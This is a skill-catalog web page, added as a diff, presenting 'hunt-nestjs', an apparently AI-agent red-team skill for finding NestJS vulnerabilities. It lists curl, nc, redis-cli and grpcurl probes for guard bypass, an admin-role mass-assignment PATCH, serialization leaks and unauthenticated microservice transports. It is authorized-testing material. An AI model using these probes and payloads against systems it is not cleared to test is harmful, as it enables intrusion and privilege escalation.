@@ -1,0 +1,138 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt NestJS-specific vulnerabilities: guard bypass, decorator gaps, and microservice auth drift.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>NestJS Security Hunting · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>NestJS Security Hunting</h1>
+<p class="lede">Hunt NestJS-specific vulnerabilities: guard bypass, decorator gaps, and microservice auth drift.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-nestjs-56a9305292/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-nestjs-56a9305292-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nestjs/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nestjs/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Hunt NestJS-specific vulnerabilities in guard bypass via decorator stack gaps, Reflector metadata mismatches between global/controller/method guards, ValidationPipe whitelist and transform exploits, and microservice transport authentication drift. NestJS&#x27;s architectural patterns — decorators, dependency injection, module system, multi-transport support — create unique attack surface across HTTP, WebSocket, and RPC transports.</p><h4>When to Use</h4><ul><li>Target uses NestJS (indicated by <code>x-powered-by: NestJS</code> or TypeScript decorator patterns in error messages).</li><li>GraphQL endpoints exist alongside REST API.</li><li>Microservice transports (TCP, Redis, NATS, MQTT, gRPC) are configured.</li><li>Swagger/OpenAPI docs are exposed at <code>/api</code> or <code>/api-json</code>.</li><li>CRUD endpoints follow predictable NestJS naming conventions.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>grpcurl</code>, <code>jq</code>, <code>redis-cli</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># NestJS fingerprinting
+curl --max-time 30 --connect-timeout 10 -skI &quot;https://target.com/api&quot; | grep -iE &quot;x-powered-by|server&quot;
+# Look for: x-powered-by: NestJS
+
+# Swagger docs
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api&quot; -w &quot;%{http_code}\n&quot; -o /dev/null
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api-json&quot; | jq &#x27;.paths | keys[]&#x27; 2&gt;/dev/null</code></pre><h4>Quick Detection</h4><pre><code class="language-bash"># NestJS fingerprinting
+curl --max-time 30 --connect-timeout 10 -skI &quot;https://target.com/api&quot; | grep -iE &quot;x-powered-by|server&quot;
+# Look for: x-powered-by: NestJS
+
+# Swagger docs
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api&quot; -w &quot;%{http_code}\n&quot; -o /dev/null
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api-json&quot; | jq &#x27;.paths | keys[]&#x27; 2&gt;/dev/null</code></pre><h4>Procedure</h4><h5>Phase 1 — Guard Bypass via Decorator Stack Gaps</h5><pre><code class="language-bash"># NestJS guard resolution: global → controller → method
+# A @Public() or @SkipAuth() on one method doesn&#x27;t affect others
+# BUT: route parameter confusion can bypass guards
+
+# Test all HTTP methods on guarded endpoints
+for method in GET POST PUT PATCH DELETE OPTIONS; do
+  curl --max-time 30 --connect-timeout 10 -sk -X &quot;$method&quot; &quot;https://target.com/api/admin/users&quot; \
+    -w &quot;$method — %{http_code}\n&quot; -o /dev/null
+done
+
+# Controller-level guard with method-level override
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/admin/health&quot;     # may be @Public
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/admin/config&quot;     # may be @Public</code></pre><h5>Phase 2 — Reflector Metadata Mismatches</h5><pre><code class="language-bash"># Global guard checks @Roles() metadata
+# But controller-level guard may use different metadata key
+# This creates gaps where global guard has no metadata to check → passes
+
+# Test endpoints with different role requirements
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/users&quot; -H &quot;Authorization: Bearer TOKEN&quot; \
+  -w &quot;GET users — %{http_code}\n&quot; -o /dev/null
+
+curl --max-time 30 --connect-timeout 10 -sk -X DELETE &quot;https://target.com/api/users/1&quot; -H &quot;Authorization: Bearer TOKEN&quot; \
+  -w &quot;DELETE user — %{http_code}\n&quot; -o /dev/null
+
+# Custom parameter decorators may bypass guard checks
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/users?userId=VICTIM_ID&quot; \
+  -H &quot;Authorization: Bearer TOKEN&quot; \
+  -w &quot;param decorator — %{http_code}\n&quot; -o /dev/null</code></pre><h5>Phase 3 — ValidationPipe Exploitation</h5><pre><code class="language-bash"># ValidationPipe with whitelist: true strips unknown fields
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/users&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:&quot;test&quot;,&quot;isAdmin&quot;:true}&#x27;   # isAdmin stripped if not in DTO
+
+# BUT: transform: true enables implicit type conversion
+# Primitive types auto-converted → string &quot;true&quot; → boolean true
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/users&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:&quot;test&quot;,&quot;isActive&quot;:&quot;true&quot;}&#x27;  # string coerced to boolean
+
+# ValidationPipe with skipMissingProperties: true
+# PATCH with only the fields you want to change — skips validation of missing fields
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/users/me&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;role&quot;:&quot;admin&quot;}&#x27;  # only role updated, no other validation</code></pre><h5>Phase 4 — Serialization Leaks</h5><pre><code class="language-bash"># ClassSerializerInterceptor absence — returns full entity
+# With interceptor: returns only @Expose() fields
+# Without interceptor: returns ALL entity fields including password hash
+
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/users/1&quot; | jq &#x27;keys&#x27; 2&gt;/dev/null
+# Look for: password, passwordHash, secretKey, internalNotes, etc.
+
+# @Exclude() on entity but interceptor not applied globally
+# → controller without interceptor leaks excluded fields</code></pre><h5>Phase 5 — Microservice Transport Auth Drift</h5><pre><code class="language-bash"># NestJS microservices support multiple transports
+# Auth enforced on HTTP may be absent on TCP/Redis/NATS
+
+# TCP transport (default port 3000)
+echo &#x27;{&quot;pattern&quot;:&quot;getUser&quot;,&quot;data&quot;:{&quot;id&quot;:1}}&#x27; | nc target.com 3000
+
+# Redis transport — check if Redis is exposed
+redis-cli -h target.com PUBLISH &quot;get_user&quot; &#x27;{&quot;id&quot;:1}&#x27;
+
+# gRPC transport — check reflection
+grpcurl -plaintext target.com:5000 list
+
+# @MessagePattern without @UseGuards()
+# → microservice handler has no authentication at all</code></pre><h5>Phase 6 — Module Boundary Leaks</h5><pre><code class="language-bash"># @Global() modules export providers to all other modules
+# If AuthModule is @Global(), token validation available everywhere
+# BUT: some modules may import AuthModule manually and use a WEAKER guard
+
+# CRUD generator auto-endpoints
+# nestjsx/crud creates standard CRUD without explicit @UseGuards()
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/users&quot;           # GET all
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/users/1&quot;         # GET one
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/users&quot;   # CREATE
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/users/1&quot; # UPDATE
+curl --max-time 30 --connect-timeout 10 -sk -X DELETE &quot;https://target.com/api/users/1&quot; # DELETE</code></pre><h4>Pitfalls</h4><ul><li><strong>NestJS Swagger module may expose all endpoints regardless of auth.</strong> Always check <code>/api-json</code> for hidden endpoints.</li><li><strong><code>@Public()</code> decorator is framework-specific (not built into NestJS).</strong> Different projects use <code>@SkipAuth()</code>, <code>@NoAuth()</code>, or <code>@AllowAnonymous()</code>.</li><li><strong>Microservice transports often run on internal ports.</strong> Test from within the target network if possible.</li><li><strong><code>@Res({ passthrough: true })</code> bypasses the standard response pipeline.</strong> Response headers and status codes can be injected.</li></ul><h4>Verification</h4><ol><li>An endpoint with <code>@UseGuards(AuthGuard)</code> at controller level accepts requests at method level without auth.</li><li>Serializer interceptor absence reveals internal fields (password hash, internal notes, tokens).</li><li>Microservice handler processes requests without any authentication while HTTP equivalent requires JWT.</li><li>CRUD auto-endpoints expose create/update/delete operations without explicit authorization.</li></ol><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-graphql</code></strong> — NestJS GraphQL endpoints with @nestjs/graphql decorators.</li><li><strong><code>hunt-api-misconfig</code></strong> — Broader API misconfigurations including guard and pipe gaps.</li><li><strong><code>hunt-idor</code></strong> — Object-level authorization through NestJS parameter decorators.</li><li><strong><code>hunt-write-gap</code></strong> — NestJS PATCH endpoints that accept writes without read authorization.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nestjs">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-nestjs</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 daeb3063fee29ad728ed7916cbf00da4f2557ed8f6be2af1aa764b7fe22bf505</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
